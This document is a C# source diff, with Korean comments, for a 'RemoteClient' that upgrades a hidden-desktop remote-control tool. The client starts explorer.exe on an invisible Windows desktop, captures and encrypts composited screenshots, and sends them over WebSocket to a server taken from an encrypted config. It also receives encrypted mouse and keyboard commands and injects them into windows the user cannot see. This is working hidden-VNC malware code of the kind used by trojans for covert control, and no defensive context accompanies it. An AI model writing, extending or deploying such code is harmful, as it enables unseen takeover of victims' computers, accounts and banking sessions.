@@ -1,4 +1,5 @@
 using System;
+using System.Collections.Generic;
 using System.Drawing;
 using System.Drawing.Imaging;
 using System.IO;
@@ -25,16 +26,13 @@ namespace RemoteClient
         [DllImport("user32.dll")]
         static extern bool EnumDesktopWindows(IntPtr hDesktop, EnumWindowsProc lpfn, IntPtr lParam);
 
-        [DllImport("user32.dll")]
-        static extern bool EnumChildWindows(IntPtr hwndParent, EnumWindowsProc lpEnumFunc, IntPtr lParam);
-
         delegate bool EnumWindowsProc(IntPtr hWnd, IntPtr lParam);
-
-        [DllImport("user32.dll", CharSet = CharSet.Auto)]
-        static extern int GetClassName(IntPtr hWnd, StringBuilder lpClassName, int nMaxCount);
 
         [DllImport("user32.dll")]
         static extern bool IsWindowVisible(IntPtr hWnd);
+
+        [DllImport("user32.dll")]
+        static extern bool IsIconic(IntPtr hWnd);
 
         [DllImport("user32.dll")]
         static extern bool GetWindowRect(IntPtr hWnd, out RECT lpRect);
@@ -45,6 +43,15 @@ namespace RemoteClient
         [DllImport("user32.dll")]
         static extern bool PostMessage(IntPtr hWnd, uint Msg, IntPtr wParam, IntPtr lParam);
 
+        [DllImport("user32.dll")]
+        static extern bool ScreenToClient(IntPtr hWnd, ref POINT lpPoint);
+
+        [DllImport("user32.dll")]
+        static extern IntPtr ChildWindowFromPointEx(IntPtr hwndParent, POINT pt, uint uFlags);
+
+        [DllImport("user32.dll")]
+        static extern int GetWindowLong(IntPtr hWnd, int nIndex);
+
         [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Auto)]
         static extern bool CreateProcess(
             string lpApplicationName, string lpCommandLine, IntPtr lpProcessAttributes,
@@ -54,6 +61,9 @@ namespace RemoteClient
 
         [StructLayout(LayoutKind.Sequential)]
         struct RECT { public int Left, Top, Right, Bottom; }
+
+        [StructLayout(LayoutKind.Sequential)]
+        struct POINT { public int X, Y; }
 
         [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Auto)]
         struct STARTUPINFO
@@ -70,18 +80,28 @@ namespace RemoteClient
 
         const uint GENERIC_ALL = 0x10000000;
         const uint PW_RENDERFULLCONTENT = 0x00000002;
+        const int GWL_EXSTYLE = -20;
+        const int WS_EX_TOOLWINDOW = 0x00000080;
+        const uint CWP_SKIPINVISIBLE = 0x0001;
+        const uint CWP_SKIPDISABLED = 0x0002;
+
         const uint WM_ACTIVATE = 0x0006;
+        const uint WM_MOUSEMOVE = 0x0200;
         const uint WM_LBUTTONDOWN = 0x0201;
         const uint WM_LBUTTONUP = 0x0202;
+        const uint WM_RBUTTONDOWN = 0x0204;
+        const uint WM_RBUTTONUP = 0x0205;
+        const uint WM_MOUSEWHEEL = 0x020A;
         const uint WM_KEYDOWN = 0x0100;
         const uint WM_KEYUP = 0x0101;
         const uint WM_CHAR = 0x0102;
 
         static IntPtr _hDesktop = IntPtr.Zero;
-        static IntPtr _mainHwnd = IntPtr.Zero;
-        static IntPtr _inputHwnd = IntPtr.Zero;
+        static IntPtr _focusedHwnd = IntPtr.Zero;
         static ClientWebSocket _ws = new ClientWebSocket();
         static ClientConfig _config;
+        static int _screenW = 1280;
+        static int _screenH = 800;
 
         static void Main(string[] args)
         {
@@ -97,12 +117,13 @@ namespace RemoteClient
             _config = CryptoHelper.DecryptConfigFile(configPath);
             string serverUrl = $"ws://{_config.ServerIp}:{_config.ServerPort}/ws/agent";
 
-            string desktopName = "Win48HiddenDesktop";
+            string desktopName = "FullRdpHiddenDesktop";
             _hDesktop = CreateDesktop(desktopName, IntPtr.Zero, IntPtr.Zero, 0, GENERIC_ALL, IntPtr.Zero);
 
+            // 전체 Windows 데스크톱 셸(explorer.exe) 실행
             STARTUPINFO si = new STARTUPINFO { cb = Marshal.SizeOf(typeof(STARTUPINFO)), lpDesktop = desktopName };
-            string chromeCmd = @"C:\Program Files\Google\Chrome\Application\chrome.exe --disable-gpu --window-size=1280,800 --window-position=0,0 https://google.com";
-            CreateProcess(null, chromeCmd, IntPtr.Zero, IntPtr.Zero, false, 0, IntPtr.Zero, null, ref si, out _);
+            string explorerPath = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.Windows), "explorer.exe");
+            CreateProcess(explorerPath, null, IntPtr.Zero, IntPtr.Zero, false, 0, IntPtr.Zero, null, ref si, out _);
 
             ConnectAndRunAsync(serverUrl).GetAwaiter().GetResult();
         }
@@ -110,9 +131,9 @@ namespace RemoteClient
         static async Task ConnectAndRunAsync(string serverUrl)
         {
             await _ws.ConnectAsync(new Uri(serverUrl), CancellationToken.None);
-            Console.WriteLine("암호화 서버 연결 성공: " + serverUrl);
+            Console.WriteLine("전체 데스크톱 원격 세션 연결됨: " + serverUrl);
 
-            Thread captureThread = new Thread(CaptureLoop) { IsBackground = true };
+            Thread captureThread = new Thread(CaptureDesktopLoop) { IsBackground = true };
             captureThread.Start();
 
             byte[] buffer = new byte[16384];
@@ -126,127 +147,159 @@ namespace RemoteClient
 
                 byte[] plainBytes = CryptoHelper.DecryptPacket(cipherCmd, _config.SessionKey);
                 string cmd = Encoding.UTF8.GetString(plainBytes);
-                ProcessCommand(cmd);
+                ProcessRdpCommand(cmd);
             }
         }
 
-        static void CaptureLoop()
+        // 모든 창을 Z-Order 역순(뒤->앞)으로 합성하여 전체 모니터 화면처럼 렌더링
+        static void CaptureDesktopLoop()
         {
             SetThreadDesktop(_hDesktop);
-            Thread.Sleep(2000);
+            Thread.Sleep(2500); // explorer.exe 셸 초기화 대기
 
             while (_ws.State == WebSocketState.Open)
             {
-                if (_mainHwnd == IntPtr.Zero)
+                List<IntPtr> windows = new List<IntPtr>();
+                EnumDesktopWindows(_hDesktop, (hWnd, _) =>
                 {
-                    EnumDesktopWindows(_hDesktop, (hWnd, _) =>
+                    if (IsWindowVisible(hWnd) && !IsIconic(hWnd))
                     {
-                        if (!IsWindowVisible(hWnd)) return true;
-                        StringBuilder sb = new StringBuilder(256);
-                        GetClassName(hWnd, sb, sb.Capacity);
-                        if (sb.ToString() == "Chrome_WidgetWin_1")
-                        {
-                            _mainHwnd = hWnd;
-                            return false;
-                        }
-                        return true;
-                    }, IntPtr.Zero);
-                }
-
-                if (_mainHwnd != IntPtr.Zero)
-                {
-                    if (_inputHwnd == IntPtr.Zero)
-                    {
-                        EnumChildWindows(_mainHwnd, (hWnd, _) =>
-                        {
-                            StringBuilder sb = new StringBuilder(256);
-                            GetClassName(hWnd, sb, sb.Capacity);
-                            if (sb.ToString() == "Chrome_RenderWidgetHostHWND")
-                            {
-                                _inputHwnd = hWnd;
-                                return false;
-                            }
-                            return true;
-                        }, IntPtr.Zero);
+                        windows.Add(hWnd);
                     }
+                    return true;
+                }, IntPtr.Zero);
 
-                    GetWindowRect(_mainHwnd, out RECT rect);
-                    int w = rect.Right - rect.Left;
-                    int h = rect.Bottom - rect.Top;
+                // 가장 뒤쪽 창(바탕화면)부터 가장 앞쪽 활성 창 순서로 뒤집기
+                windows.Reverse();
 
-                    if (w > 0 && h > 0)
+                using (Bitmap fullScreen = new Bitmap(_screenW, _screenH))
+                using (Graphics g = Graphics.FromImage(fullScreen))
+                {
+                    g.Clear(Color.FromArgb(0, 120, 215)); // 기본 데스크톱 배경색
+
+                    foreach (IntPtr hWnd in windows)
                     {
-                        using (Bitmap bmp = new Bitmap(w, h))
-                        {
-                            using (Graphics g = Graphics.FromImage(bmp))
-                            {
-                                IntPtr hdc = g.GetHdc();
-                                PrintWindow(_mainHwnd, hdc, PW_RENDERFULLCONTENT);
-                                g.ReleaseHdc(hdc);
-                            }
+                        GetWindowRect(hWnd, out RECT r);
+                        int w = r.Right - r.Left;
+                        int h = r.Bottom - r.Top;
+                        if (w <= 0 || h <= 0) continue;
 
-                            using (MemoryStream ms = new MemoryStream())
+                        using (Bitmap winBmp = new Bitmap(w, h))
+                        {
+                            using (Graphics wg = Graphics.FromImage(winBmp))
                             {
-                                bmp.Save(ms, ImageFormat.Jpeg);
-                                byte[] encryptedFrame = CryptoHelper.EncryptPacket(ms.ToArray(), _config.SessionKey);
-                                _ws.SendAsync(new ArraySegment<byte>(encryptedFrame), WebSocketMessageType.Binary, true, CancellationToken.None).Wait();
+                                IntPtr hdc = wg.GetHdc();
+                                PrintWindow(hWnd, hdc, PW_RENDERFULLCONTENT);
+                                wg.ReleaseHdc(hdc);
                             }
+                            g.DrawImage(winBmp, r.Left, r.Top);
                         }
                     }
+
+                    using (MemoryStream ms = new MemoryStream())
+                    {
+                        fullScreen.Save(ms, ImageFormat.Jpeg);
+                        byte[] encryptedFrame = CryptoHelper.EncryptPacket(ms.ToArray(), _config.SessionKey);
+                        _ws.SendAsync(new ArraySegment<byte>(encryptedFrame), WebSocketMessageType.Binary, true, CancellationToken.None).Wait();
+                    }
                 }
-                Thread.Sleep(120);
+                Thread.Sleep(100);
             }
         }
 
-        static void ProcessCommand(string cmd)
+        // 화면 좌표 (x, y)에 있는 최상위 창 및 최하위 자식 컨트롤 탐색
+        static IntPtr FindTargetControlAt(int screenX, int screenY, out POINT clientPt)
         {
-            if (_mainHwnd == IntPtr.Zero) return;
-
-            string[] parts = cmd.Split(new[] { '|' }, 3);
-
-            if (parts[0] == "CLICK" && parts.Length == 3)
+            IntPtr topHwnd = IntPtr.Zero;
+            EnumDesktopWindows(_hDesktop, (hWnd, _) =>
             {
-                int rawX = int.Parse(parts[1]);
-                int rawY = int.Parse(parts[2]);
-
-                GetWindowRect(_mainHwnd, out RECT mainRect);
-                IntPtr target = _mainHwnd;
-                int adjX = rawX;
-                int adjY = rawY;
-
-                if (_inputHwnd != IntPtr.Zero && GetWindowRect(_inputHwnd, out RECT renderRect))
+                if (!IsWindowVisible(hWnd) || IsIconic(hWnd)) return true;
+                GetWindowRect(hWnd, out RECT r);
+                if (screenX >= r.Left && screenX <= r.Right && screenY >= r.Top && screenY <= r.Bottom)
                 {
-                    int offsetX = renderRect.Left - mainRect.Left;
-                    int offsetY = renderRect.Top - mainRect.Top;
-
-                    if (rawX >= offsetX && rawY >= offsetY)
-                    {
-                        target = _inputHwnd;
-                        adjX = rawX - offsetX;
-                        adjY = rawY - offsetY;
-                    }
+                    topHwnd = hWnd;
+                    return false; // Z-Order 맨 위 창 발견 시 중단
                 }
+                return true;
+            }, IntPtr.Zero);
 
-                IntPtr lParam = (IntPtr)((adjY << 16) | (adjX & 0xFFFF));
-                PostMessage(target, WM_ACTIVATE, (IntPtr)1, IntPtr.Zero);
-                PostMessage(target, WM_LBUTTONDOWN, (IntPtr)1, lParam);
-                Thread.Sleep(20);
-                PostMessage(target, WM_LBUTTONUP, IntPtr.Zero, lParam);
-            }
-            else if (parts[0] == "TEXT" && parts.Length >= 2)
+            clientPt = new POINT { X = screenX, Y = screenY };
+            if (topHwnd == IntPtr.Zero) return IntPtr.Zero;
+
+            _focusedHwnd = topHwnd;
+            IntPtr current = topHwnd;
+
+            // 자식 컨트롤 계층을 끝까지 파고들어 실제 버튼/입력창/렌더러 핸들 찾기
+            while (true)
             {
-                IntPtr target = _inputHwnd != IntPtr.Zero ? _inputHwnd : _mainHwnd;
-                PostMessage(target, WM_ACTIVATE, (IntPtr)1, IntPtr.Zero);
+                POINT pt = new POINT { X = screenX, Y = screenY };
+                ScreenToClient(current, ref pt);
+                IntPtr child = ChildWindowFromPointEx(current, pt, CWP_SKIPINVISIBLE | CWP_SKIPDISABLED);
+                if (child == IntPtr.Zero || child == current)
+                {
+                    clientPt = pt;
+                    break;
+                }
+                current = child;
+            }
+            return current;
+        }
+
+        static void ProcessRdpCommand(string cmd)
+        {
+            string[] parts = cmd.Split(new[] { '|' }, 4);
+            string action = parts[0];
+
+            if ((action == "MDOWN" || action == "MUP" || action == "MMOVE") && parts.Length == 4)
+            {
+                int btn = int.Parse(parts[1]); // 0: 좌클릭, 2: 우클릭
+                int x = int.Parse(parts[2]);
+                int y = int.Parse(parts[3]);
+
+                IntPtr target = FindTargetControlAt(x, y, out POINT pt);
+                if (target == IntPtr.Zero) return;
+
+                IntPtr lParam = (IntPtr)((pt.Y << 16) | (pt.X & 0xFFFF));
+                if (action == "MDOWN")
+                {
+                    PostMessage(_focusedHwnd, WM_ACTIVATE, (IntPtr)1, IntPtr.Zero);
+                    PostMessage(target, btn == 2 ? WM_RBUTTONDOWN : WM_LBUTTONDOWN, (IntPtr)(btn == 2 ? 2 : 1), lParam);
+                }
+                else if (action == "MUP")
+                {
+                    PostMessage(target, btn == 2 ? WM_RBUTTONUP : WM_LBUTTONUP, IntPtr.Zero, lParam);
+                }
+                else if (action == "MMOVE")
+                {
+                    PostMessage(target, WM_MOUSEMOVE, (IntPtr)(btn == 1 ? 1 : 0), lParam);
+                }
+            }
+            else if (action == "WHEEL" && parts.Length == 4)
+            {
+                int delta = int.Parse(parts[1]);
+                int x = int.Parse(parts[2]);
+                int y = int.Parse(parts[3]);
+
+                IntPtr target = FindTargetControlAt(x, y, out _);
+                if (target != IntPtr.Zero)
+                {
+                    IntPtr wParam = (IntPtr)((-delta) << 16);
+                    IntPtr lParam = (IntPtr)((y << 16) | (x & 0xFFFF));
+                    PostMessage(target, WM_MOUSEWHEEL, wParam, lParam);
+                }
+            }
+            else if (action == "TEXT" && parts.Length >= 2)
+            {
+                if (_focusedHwnd == IntPtr.Zero) return;
                 foreach (char c in parts[1])
-                    PostMessage(target, WM_CHAR, (IntPtr)c, IntPtr.Zero);
+                    PostMessage(_focusedHwnd, WM_CHAR, (IntPtr)c, IntPtr.Zero);
             }
-            else if (parts[0] == "KEY" && parts.Length == 2)
+            else if (action == "KEY" && parts.Length == 2)
             {
-                IntPtr target = _inputHwnd != IntPtr.Zero ? _inputHwnd : _mainHwnd;
+                if (_focusedHwnd == IntPtr.Zero) return;
                 int vk = int.Parse(parts[1]);
-                PostMessage(target, WM_ACTIVATE, (IntPtr)1, IntPtr.Zero);
-                PostMessage(target, WM_KEYDOWN, (IntPtr)vk, IntPtr.Zero);
-                PostMessage(target, WM_KEYUP, (IntPtr)vk, IntPtr.Zero);
+                PostMessage(_focusedHwnd, WM_KEYDOWN, (IntPtr)vk, IntPtr.Zero);
+                PostMessage(_focusedHwnd, WM_KEYUP, (IntPtr)vk, IntPtr.Zero);
             }
         }
     }
